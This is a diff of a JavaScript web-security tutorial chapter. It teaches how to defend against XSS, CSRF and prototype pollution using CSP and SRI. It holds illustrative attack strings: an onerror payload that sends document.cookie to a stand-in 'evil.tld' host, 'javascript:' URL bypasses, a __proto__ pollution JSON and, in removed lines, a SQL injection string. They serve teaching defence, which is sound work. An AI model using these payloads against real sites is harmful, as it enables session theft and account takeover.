@@ -7,7 +7,9 @@ tags: ["security"]
 
 # 29 — Security: XSS, CSRF, CSP & Prototype Pollution
 
-**Practice goal** · Render a literal tag without creating an element.
+Browsers execute code from hostile networks inside a shared-origin sandbox where a single unescaped DOM sink, permissive cookie, or recursive object merge hands an attacker complete control over a user's session. Security in JavaScript is about **context-aware boundaries**: keeping untrusted text out of HTML/URL/code parsers, isolating cross-origin state transitions, locking down `Object.prototype`, and layering Content Security Policy (CSP) so a single bug never becomes full account takeover.
+
+**Practice goal** · Render untrusted strings safely without invoking the browser's HTML parser.
 
 ## Quick prediction
 
@@ -15,14 +17,16 @@ What happens here, and why?
 
 ::code-wrapper{language="javascript"}
 ```javascript
-const label = document.createElement('span'); label.textContent = '<b>Sale</b>'; console.log(label.children.length)
+const label = document.createElement("span");
+label.textContent = "<b>Sale</b>";
+console.log(label.children.length);
 ```
 ::
 
 <details>
 <summary>Check your reasoning</summary>
 
-Prints zero. Text insertion creates no markup. Keep untrusted labels in text nodes.
+Prints `0`. Assigning `textContent` replaces the node's children with a single raw `Text` node—bypassing the HTML parser completely so `<b>` remains inert literal characters.
 
 </details>
 
@@ -31,391 +35,204 @@ Prints zero. Text insertion creates no markup. Keep untrusted labels in text nod
 
 ::code-wrapper{language="javascript"}
 ```javascript
-const safeLabel = text => document.createTextNode(text)
+const safeBadge = (text) => Object.assign(document.createElement("span"), { textContent: text });
 ```
 ::
 
-Append the returned node. Even angle brackets remain literal text.
+Even `<img src=x onerror=alert(1)>` renders harmlessly as visible text when assigned to `textContent`.
 
 </details>
 
-## XSS: Cross-Site Scripting Prevention
+## Cross-Site Scripting (XSS) & Dangerous Sinks
+
+XSS happens whenever untrusted data crosses into a browser **code or markup parser**:
+- **Stored XSS**: Attacker saves payload in your DB (e.g., profile bio); executes in every visitor's browser.
+- **Reflected XSS**: Payload bounces off a server query string directly into rendered HTML.
+- **DOM XSS**: Client-side JavaScript reads `location.search` / `location.hash` and feeds a dangerous sink.
+
+**❌ Naive — Injecting interpolated HTML directly into `innerHTML`**
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── XSS: attacker injects malicious HTML/JS into a page ──
-// Three types:
-// 1. Stored XSS: payload saved in DB, rendered for all users (most severe)
-// 2. Reflected XSS: payload in URL, reflected back in the page
-// 3. DOM-based XSS: payload injected via client-side DOM manipulation
-
-// ❌ NAIVE — innerHTML renders raw HTML (XSS vulnerability)
-function renderUserInput(input) {
-    document.querySelector("#output").innerHTML = input;  // XSS!
+function renderComment(author, body) {
+  // If author is `<img src=x onerror="fetch('https://evil.tld/?'+document.cookie)">`, JS executes!
+  document.querySelector("#feed").innerHTML += `<p><b>${author}</b>: ${body}</p>`;
 }
-renderUserInput('<img src=x onerror="alert(document.cookie)">');  // script executes
-
-// ✅ SAFE — textContent treats input as text (no HTML parsing)
-function renderSafe(input) {
-    document.querySelector("#output").textContent = input;  // escaped as text
-}
-renderSafe('<img src=x onerror="alert(1)">');  // displays as literal text
-
-// ✅ SAFE — sanitize HTML with DOMPurify (allow safe tags, strip scripts)
-import DOMPurify from "dompurify";
-function renderSanitized(html) {
-    const clean = DOMPurify.sanitize(html, {
-        ALLOWED_TAGS: ["b", "i", "em", "strong", "a", "p", "br"],
-        ALLOWED_ATTR: ["href", "title"],
-        FORBID_ATTR: ["style", "onerror", "onclick"],  // explicit deny list
-    });
-    document.querySelector("#output").innerHTML = clean;
-}
-renderSanitized('<b>safe</b><script>alert("xss")</script>');  // <b>safe</b> (script stripped)
 ```
 ::
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── Dangerous sinks (never pass user input to these) ──
-element.innerHTML = userInput;       // ❌ HTML injection
-document.write(userInput);           // ❌ overwrites the page
-element.setAttribute("onclick", userInput);  // ❌ event handler injection
-element.outerHTML = userInput;       // ❌ replaces element
-eval(userInput);                     // ❌ code execution
-setTimeout(userInput, 0);            // ❌ string arg = eval
-setInterval(userInput, 1000);        // ❌ string arg = eval
-new Function(userInput);             // ❌ creates a function from a string
-```
-::
-
-## XSS in Template Literals and URL Contexts
+**✅ Pro Fix — Build DOM nodes with `textContent` (or sanitize rich HTML with DOMPurify)**
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── Template literals with user input → XSS if inserted into HTML ──
-const userName = '<img src=x onerror="alert(1)">';
-document.querySelector("#greeting").innerHTML = `Hello, ${userName}!`;  // ❌ XSS
-
-// ✅ Escape HTML entities before inserting
-function escapeHtml(str) {
-    const div = document.createElement("div");
-    div.textContent = str;  // browser escapes: < → &lt;, > → &gt;, etc.
-    return div.innerHTML;
+function renderComment(author, body) {
+  const p = document.createElement("p");
+  const b = document.createElement("b");
+  b.textContent = author;
+  p.append(b, `: ${body}`); // element.append() treats strings as safe Text nodes!
+  document.querySelector("#feed").append(p);
 }
-document.querySelector("#greeting").innerHTML = `Hello, ${escapeHtml(userName)}!`;
 ```
 ::
 
+**Why**: `textContent` and `Element.prototype.append(string)` never invoke the HTML tokenizer. If you *must* render user-formatted rich HTML, pass it through `DOMPurify.sanitize(dirty, { ALLOWED_TAGS: ["b", "i", "code", "a"] })` right before insertion.
+
+### URL Scheme XSS (`javascript:` Trap)
+
+`textContent` protects HTML nodes, **not** `href` or `src` attributes! Assigning `<a href="javascript:alert(1)">` executes script when clicked—and regex blacklists fail against control-character obfuscation like `"java\tscript:alert(1)"`.
+
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── URL context: javascript: scheme is dangerous ──
-const userInput = "javascript:alert(document.cookie)";
-// ❌ NAIVE — allows javascript: URLs
-document.querySelector("#link").href = userInput;  // clicking the link executes JS
-
-// ✅ SAFE — validate the URL scheme
-function safeUrl(url) {
-    try {
-        const parsed = new URL(url, window.location.origin);
-        if (parsed.protocol === "http:" || parsed.protocol === "https:") {
-            return parsed.href;  // only http/https
-        }
-    } catch { /* invalid URL */ }
-    return "#";  // fallback for dangerous or invalid URLs
+function safeHref(rawUrl) {
+  try {
+    const url = new URL(rawUrl, window.location.origin);
+    return url.protocol === "https:" || url.protocol === "http:" ? url.href : "#";
+  } catch {
+    return "#";
+  }
 }
-document.querySelector("#link").href = safeUrl(userInput);  // "#" (blocked)
 ```
 ::
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── Attribute injection (event handlers in attributes) ──
-const userClass = 'foo" onmouseover="alert(1)';
-// ❌ NAIVE — quote breakout
-element.setAttribute("class", `custom ${userClass}`);  // class="custom foo" onmouseover="alert(1)"
-// ✅ SAFE — use setAttribute (auto-escapes quotes in the value)
-element.setAttribute("class", userClass);  // quotes escaped, no breakout
-```
-::
+## Cross-Site Request Forgery (CSRF)
 
-## CSRF: Cross-Site Request Forgery
+When a user is logged into `bank.example`, an attacker page on `evil.tld` can trigger a cross-site form `POST` to `bank.example/transfer`. If the browser attaches session cookies automatically, the server sees an authenticated request!
+
+| Defense Layer | Mechanism | What It Stops |
+|---|---|---|
+| `SameSite=Lax` / `Strict` + `Secure; HttpOnly` | Browser withholds cookie on cross-site `POST`/subrequests | Cross-site form/fetch cookie riding (`Strict` blocks top-level link navigation too) |
+| Anti-CSRF Token (`X-CSRF-Token`) | Cryptographic per-session token verified on state-changing requests | Forged requests (Same-Origin Policy blocks `evil.tld` from reading the token) |
+| `Origin` / `Sec-Fetch-Site` Header Check | Server rejects state mutations when `Sec-Fetch-Site: cross-site` | Browser-originated cross-site mutations without relying solely on cookies |
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── CSRF: attacker tricks a user's browser into sending a request to your site ──
-// The browser includes cookies → the request appears authenticated.
-// Attack vector: <img src="https://bank.com/transfer?to=attacker&amount=1000">
-
-// ── Defense 1: CSRF tokens (synchronizer pattern) ──
-// Server generates a random token, embeds it in the form, validates on POST.
-// Attackers can't read the token (same-origin policy prevents cross-site reads).
-
-// Frontend: include the token in requests
-const csrfToken = document.querySelector('meta[name="csrf-token"]').content;
-fetch("/api/transfer", {
-    method: "POST",
-    headers: {
-        "Content-Type": "application/json",
-        "X-CSRF-Token": csrfToken,  // send the token in a header
-    },
-    body: JSON.stringify({ to: "alice", amount: 100 }),
-    credentials: "same-origin",  // include cookies
+const csrf = document.querySelector('meta[name="csrf-token"]')?.content;
+await fetch("/api/transfer", {
+  method: "POST",
+  credentials: "same-origin",
+  headers: { "Content-Type": "application/json", "X-CSRF-Token": csrf },
+  body: JSON.stringify({ to: "ada", cents: 2500 }),
 });
 ```
 ::
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── Defense 2: SameSite cookies (prevent cross-site cookie transmission) ──
-// Server sets: Set-Cookie: session=abc123; SameSite=Strict; Secure; HttpOnly
-// SameSite=Strict: cookie never sent on cross-site requests (most secure)
-// SameSite=Lax: cookie sent on top-level navigation (links), not on subrequests
-// SameSite=None: cookie always sent (requires Secure — HTTPS only)
+## Content Security Policy (CSP) & Subresource Integrity (SRI)
 
-// ── Defense 3: custom header requirement (not achievable with plain forms) ──
-// Require a custom header (X-Requested-With) — plain HTML forms can't set custom headers.
-// Attackers can't send custom headers cross-origin without CORS permission.
-fetch("/api/data", {
-    headers: { "X-Requested-With": "XMLHttpRequest" },  // custom header
-    credentials: "same-origin",
-});
-```
-::
-
-## Content Security Policy (CSP)
+CSP is your defense-in-depth seatbelt: an HTTP response header telling the browser to **refuse inline scripts, `eval()`, and unauthorized network exfiltration** even if an XSS bug slips into your DOM code.
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── CSP: restrict what resources the browser is allowed to load ──
-// Set via HTTP header or <meta http-equiv="Content-Security-Policy" content="...">
-
-// ── Strict CSP (prevents XSS, inline scripts, unauthorized connections) ──
-const csp = [
-    "default-src 'self'",                    // default: only same origin
-    "script-src 'self'",                     // scripts: only same origin (no inline)
-    "style-src 'self' 'unsafe-inline'",      // styles: same origin + inline (for CSS-in-JS)
-    "img-src 'self' data: https:",           // images: same origin, data URIs, HTTPS
-    "connect-src 'self' https://api.example.com",  // fetch/XHR: same origin + API
-    "font-src 'self' https://fonts.gstatic.com",   // fonts: same origin + Google Fonts
-    "frame-ancestors 'none'",                // prevent framing (clickjacking)
-    "base-uri 'self'",                       // <base> tag: only same origin
-    "form-action 'self'",                    // form submissions: only same origin
-    "object-src 'none'",                     // no <object>/<embed> (Flash, Java)
-    "upgrade-insecure-requests",             // upgrade HTTP to HTTPS
+// Sent as the HTTP `Content-Security-Policy` response header per request:
+const buildCspHeader = (nonce) => [
+  "default-src 'none'",
+  `script-src 'self' 'nonce-${nonce}' 'strict-dynamic'`, // blocks injected inline <script> & onerror=
+  "style-src 'self'",
+  "img-src 'self' data: https:",
+  "connect-src 'self' https://api.example.com",
+  "object-src 'none'",
+  "base-uri 'none'",       // blocks <base href="https://evil.tld"> script hijacking
+  "frame-ancestors 'none'", // prevents clickjacking iframes
 ].join("; ");
 ```
 ::
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── Nonce-based CSP (allow specific inline scripts) ──
-// Server generates a unique nonce per request:
-// Content-Security-Policy: script-src 'self' 'nonce-random123'
-// <script nonce="random123">console.log("allowed");</script>
-// The nonce changes per request — attackers can't guess it.
+When loading third-party CDN scripts without `'strict-dynamic'`, pin their exact cryptographic SHA-384 hash via **Subresource Integrity (SRI)** so a compromised CDN cannot serve tampered code:
 
-// ── Hash-based CSP (allow scripts by their content hash) ──
-// script-src 'self' 'sha256-abc123...'
-// Only scripts with the matching hash execute.
-```
-::
-
-::code-wrapper{language="javascript"}
-```javascript
-// ── Reporting (monitor violations without blocking) ──
-// Content-Security-Policy-Report-Only: default-src 'self'; report-to /csp-report
-// Sends violation reports to /csp-report (doesn't block — for testing before enforcing).
+::code-wrapper{language="html"}
+```html
+<script
+  src="https://cdn.example.com/chart.min.js"
+  integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8wC"
+  crossorigin="anonymous"
+></script>
 ```
 ::
 
 ## Prototype Pollution
 
+Because almost every plain object `{}` inherits from `Object.prototype`, mutating `Object.prototype.isAdmin = true` makes `({}).isAdmin` evaluate to `true` across your entire Node.js process or browser tab!
+
+**❌ Naive — Recursive object merge trusts `"__proto__"` and `"constructor"` keys**
+
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── Prototype pollution: attacker modifies Object.prototype ──
-// All objects inherit from Object.prototype — polluting it affects every object.
-
-// ❌ VULNERABLE — recursive merge can pollute the prototype
-function merge(target, source) {
-    for (const key in source) {
-        if (typeof source[key] === "object" && source[key] !== null) {
-            if (!target[key]) target[key] = {};
-            merge(target[key], source[key]);
-        } else {
-            target[key] = source[key];
-        }
-    }
-    return target;
+function unsafeMerge(target, src) {
+  for (const k of Object.keys(src)) {
+    if (typeof src[k] === "object" && src[k]) unsafeMerge((target[k] ??= {}), src[k]);
+    else target[k] = src[k]; // k === "__proto__" mutates Object.prototype!
+  }
+  return target;
 }
-// Attack: merge({}, JSON.parse('{"__proto__": {"isAdmin": true}}'))
-// After this, every new object has isAdmin: true → privilege escalation
-const obj = {};
-console.log(obj.isAdmin);  // true (polluted!) — every object now has isAdmin
-
-// ✅ SAFE — block __proto__, constructor, prototype keys
-function safeMerge(target, source) {
-    for (const key in source) {
-        if (key === "__proto__" || key === "constructor" || key === "prototype") {
-            continue;  // skip dangerous keys
-        }
-        if (typeof source[key] === "object" && source[key] !== null) {
-            target[key] = safeMerge(target[key] || {}, source[key]);
-        } else {
-            target[key] = source[key];
-        }
-    }
-    return target;
-}
-
-// ✅ SAFER — use Object.create(null) (no prototype)
-const map = Object.create(null);  // no __proto__, no inherited properties
-// Object.create(null) objects can't be polluted (they have no prototype chain)
-
-// ✅ BEST — use Map instead of plain objects for key-value storage
-const safeMap = new Map();
-safeMap.set("key", "value");  // no prototype pollution risk
+// unsafeMerge({}, JSON.parse('{"__proto__":{"isAdmin":true}}')) -> ({}).isAdmin === true!
 ```
 ::
 
-## Input Validation and Sanitization
+**✅ Pro Fix — Use `Map` or `Object.create(null)`, and reject prototype keys + verify `Object.hasOwn`**
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── Validate input early and strictly (never trust client-side validation alone) ──
-// Client-side: UX feedback. Server-side: security enforcement.
+const BLOCKED_KEYS = new Set(["__proto__", "prototype", "constructor"]);
 
-// ── Schema validation with a validator (e.g., Zod, Joi, yup) ──
-// Using Zod:
+function safeMerge(target, src) {
+  for (const [k, v] of Object.entries(src)) {
+    if (BLOCKED_KEYS.has(k)) continue;
+    if (v && typeof v === "object" && !Array.isArray(v)) {
+      const next = Object.hasOwn(target, k) ? target[k] : Object.create(null);
+      target[k] = safeMerge(next, v);
+    } else target[k] = v;
+  }
+  return target;
+}
+```
+::
+
+**Why**: `JSON.parse('{"__proto__": ...}')` creates `"__proto__"` as an actual **own enumerable property** on the parsed object. When a naive merge reads `target["__proto__"]`, it resolves `Object.prototype` setter/reference and writes attacker keys onto the global prototype!
+
+## Schema Validation & Parameterized Queries
+
+Client-side validation is pure UX; **server-side validation and parameterized queries** are security. Validate shapes strictly at the boundary and never interpolate values into SQL strings:
+
+::code-wrapper{language="javascript"}
+```javascript
 import { z } from "zod";
 
-const UserSchema = z.object({
-    email: z.string().email(),  // must be a valid email
-    age: z.number().int().min(0).max(150),  // integer, 0-150
-    name: z.string().min(1).max(100),  // 1-100 chars
-    role: z.enum(["user", "admin"]),  // only these values
-    website: z.string().url().optional(),  // valid URL or undefined
-});
+const TransferInput = z.object({
+  toUserId: z.number().int().positive(),
+  cents: z.number().int().min(1).max(1_000_000),
+}).strict(); // .strict() rejects unexpected extra keys
 
-// Parse and validate (throws on invalid input)
-const user = UserSchema.parse(request.body);  // throws ZodError if invalid
-// Safe parse (returns success/error instead of throwing)
-const result = UserSchema.safeParse(request.body);
-if (result.success) {
-    console.log(result.data);  // typed and validated
-} else {
-    console.log(result.error.issues);  // validation errors
-}
-```
-::
-
-::code-wrapper{language="javascript"}
-```javascript
-// ── SQL injection prevention (use parameterized queries) ──
-// ❌ NAIVE — string concatenation (SQL injection)
-const query = `SELECT * FROM users WHERE name = '${userName}'`;
-// Attack: userName = "'; DROP TABLE users; --" → SQL injection
-
-// ✅ SAFE — parameterized queries (database escapes the values)
-const safeQuery = "SELECT * FROM users WHERE name = ?";
-db.execute(safeQuery, [userName]);  // userName is escaped by the driver
-```
-::
-
-## Subresource Integrity (SRI)
-
-::code-wrapper{language="html"}
-```html
-<!-- ── SRI: verify the integrity of external scripts/styles ── -->
-<!-- If the CDN is compromised and the script changes, the browser won't execute it -->
-<script
-  src="https://cdn.example.com/library.js"
-  integrity="sha384-abc123..."
-  crossorigin="anonymous">
-</script>
-<!-- The hash must match the file content. If it doesn't, the browser blocks execution. -->
-<!-- Generate: openssl dgst -sha384 -binary library.js | openssl base64 -A -->
+const data = TransferInput.parse(req.body);
+// Parameterized query keeps values separate from the SQL AST:
+await db.query("INSERT INTO transfers (to_user_id, cents) VALUES ($1, $2)", [data.toUserId, data.cents]);
 ```
 ::
 
 ## 💡 Tips & Tricks
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── HttpOnly cookies: prevent JS from reading cookies (XSS can't steal them) ──
-// Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict
-// document.cookie → can't read "session" (HttpOnly) → XSS can't exfiltrate it
-
-// ── Use `textContent` by default, `innerHTML` only with sanitization ──
-// textContent: safe (no HTML parsing), slightly faster
-// innerHTML: only with DOMPurify or trusted content
-
-// ── Strict Transport Security (HSTS): force HTTPS ──
-// Strict-Transport-Security: max-age=31536000; includeSubDomains; preload
-// Prevents SSL stripping attacks (browser always uses HTTPS for this domain)
-
-// ── Use `rel="noopener noreferrer"` on target="_blank" links ──
-// <a href="https://external.com" target="_blank" rel="noopener noreferrer">
-// Without noopener: the new tab can access window.opener (reverse tabnabbing)
-
-// ── JSON hijacking prevention (X-Content-Type-Options: nosniff) ──
-// Set: X-Content-Type-Options: nosniff
-// Prevents the browser from MIME-sniffing (treating JSON as HTML/JS)
-```
-::
+- **Cookies**: Always store session tokens in `HttpOnly; Secure; SameSite=Lax` cookies—never in `localStorage`, where any single XSS vulnerability can read and exfiltrate `localStorage.getItem("token")` in one line.
+- **Dangerous Sinks Audit**: Ban `eval()`, `new Function(str)`, `setTimeout("code", 0)` (string argument!), `document.write()`, `innerHTML`, and `outerHTML` in ESLint so unsafe sinks require explicit security review.
+- **Headers**: Serve API JSON responses with `Content-Type: application/json` and `X-Content-Type-Options: nosniff` so browsers never MIME-sniff a user-controlled response as executable HTML.
+- **Dictionary Safety**: Use `new Map()` instead of `{}` for user-controlled key-value dictionaries—`Map.prototype.set("__proto__", x)` never touches `Object.prototype`.
 
 ## ⚠️ Edge Cases & Gotchas
 
-::code-wrapper{language="javascript"}
-```javascript
-// ── `textContent` and `innerHTML` differ on script tags ──
-const script = document.createElement("script");
-script.textContent = 'alert("executes")';  // ❌ DOES execute when inserted
-document.body.appendChild(script);  // the script runs
+- **`textContent` inside `<script>` or `<style>`**: While `div.textContent = userStr` is safe, setting `scriptEl.textContent = userStr` **executes `userStr` as JavaScript** as soon as the `<script>` tag is in the DOM! Never put untrusted strings inside `<script>` tags—pass JSON safely via `JSON.stringify(data).replace(/</g, "\\u003c")` inside `<script type="application/json">`.
+- **`JSON.stringify` inside `<script>` HTML Breakout**: Embedding `<script>window.DATA = ${JSON.stringify(userObj)}</script>` in SSR HTML is vulnerable if `userObj` contains `"</script><script>alert(1)</script>"`—the browser's HTML parser closes the `<script>` tag early before the JS parser even runs! Always escape `<` to `\u003c`.
+- **Timing Leaks**: Comparing secrets or HMAC signatures with `a === b` short-circuits on the first mismatched byte, leaking prefix length via response timing. In Node.js, always compare fixed-length digests with `crypto.timingSafeEqual(bufA, bufB)`.
+- **`Object.freeze(obj)` Myth**: Freezing an instance (`Object.freeze(config)`) does **not** protect `Object.prototype` from prototype pollution, nor does it freeze nested child objects (it is shallow).
 
-// ── Sanitization is context-dependent ──
-// DOMPurify sanitizes for HTML context. For URL context, validate the scheme.
-// For JS string context, escape quotes and backslashes.
-// No single sanitizer works in all contexts — use the right tool for each.
-```
-::
+## 🔍 Spot the Bug
+
+The developer stripped `"javascript:"` using `.startsWith()` before rendering a profile website link. How can an attacker still execute XSS on click?
 
 ::code-wrapper{language="javascript"}
 ```javascript
-// ── `javascript:` URLs can bypass naive scheme checks ──
-// "java\tscript:alert(1)" → tab character bypasses /javascript:/ regex check
-// Use new URL() and check protocol (handles encoding correctly)
-
-// ── Prototype pollution via JSON ──
-// JSON.parse('{"__proto__": {"x": 1}}') → __proto__ is a key, not the prototype
-// But if you merge this into an object with a recursive merge, it can pollute.
-```
-::
-
-::code-wrapper{language="javascript"}
-```javascript
-// ── `Object.freeze` doesn't prevent prototype pollution ──
-// Object.freeze(obj) prevents changes to obj's own properties,
-// but doesn't prevent changes to Object.prototype (the prototype).
-
-// ── CSP doesn't prevent all XSS (only limits the damage) ──
-// 'unsafe-inline' allows inline scripts (still vulnerable to inline XSS)
-// Use nonces or hashes instead of 'unsafe-inline' for strict CSP.
-```
-::
-
-## 🧠 Quick Quiz
-
-Why is this code vulnerable, and how do you fix it?
-
-::code-wrapper{language="javascript"}
-```javascript
-function highlightSearch(query) {
-    const results = document.querySelector("#results");
-    results.innerHTML = `Found: ${items
-        .filter(item => item.name.includes(query))
-        .map(item => `<li>${item.name}</li>`)
-        .join("")}`;
+function setProfileLink(anchor, userUrl) {
+  if (userUrl.toLowerCase().startsWith("javascript:")) {
+    anchor.href = "#";
+    return;
+  }
+  anchor.href = userUrl;
 }
 ```
 ::
@@ -423,48 +240,21 @@ function highlightSearch(query) {
 <details>
 <summary>Answer</summary>
 
-The `item.name` values are inserted into `innerHTML` without escaping. If an attacker can control `item.name` (e.g., by submitting a product name like `<img src=x onerror="alert(document.cookie)">`), the HTML is parsed and the script executes — **stored XSS**.
+Browsers strip leading whitespace and ASCII control characters (tabs `\t`, newlines `\n`, carriage returns `\r`) when parsing URL schemes! Passing `"  javascript:alert(document.domain)"` or `"java\tscript:alert(1)"` bypasses `.startsWith("javascript:")`, yet the browser normalizes it to `javascript:alert(...)` and executes the payload on click. Payloads using `data:text/html,...` or `vbscript:` (legacy) also bypass a single-scheme denylist.
 
-Even though `query` is used in `.filter()` (not in the HTML), the `item.name` values are rendered as raw HTML.
-
-**Fix**: Escape `item.name` before inserting into HTML:
+**Fix**: Always parse with `new URL()` and **allowlist** only safe protocols (`https:` and `http:`):
 
 ::code-wrapper{language="javascript"}
 ```javascript
-function escapeHtml(str) {
-    const div = document.createElement("div");
-    div.textContent = str;
-    return div.innerHTML;
-}
-
-function highlightSearch(query) {
-    const results = document.querySelector("#results");
-    results.innerHTML = `Found: ${items
-        .filter(item => item.name.includes(query))
-        .map(item => `<li>${escapeHtml(item.name)}</li>`)  // ✅ escape each name
-        .join("")}`;
+function setProfileLink(anchor, userUrl) {
+  try {
+    const parsed = new URL(userUrl, window.location.origin);
+    anchor.href = ["https:", "http:"].includes(parsed.protocol) ? parsed.href : "#";
+  } catch {
+    anchor.href = "#";
+  }
 }
 ```
 ::
-
-Or use `textContent` and `createElement` (no HTML parsing):
-
-::code-wrapper{language="javascript"}
-```javascript
-function highlightSearch(query) {
-    const results = document.querySelector("#results");
-    results.innerHTML = "Found:";
-    const list = document.createElement("ul");
-    for (const item of items.filter(i => i.name.includes(query))) {
-        const li = document.createElement("li");
-        li.textContent = item.name;  // ✅ textContent (no HTML parsing)
-        list.appendChild(li);
-    }
-    results.appendChild(list);
-}
-```
-::
-
-**The lesson**: every value inserted into `innerHTML` must be escaped or sanitized — including data from your own database (stored XSS). Use `textContent` for plain text, or `DOMPurify.sanitize()` for rich HTML.
 
 </details>
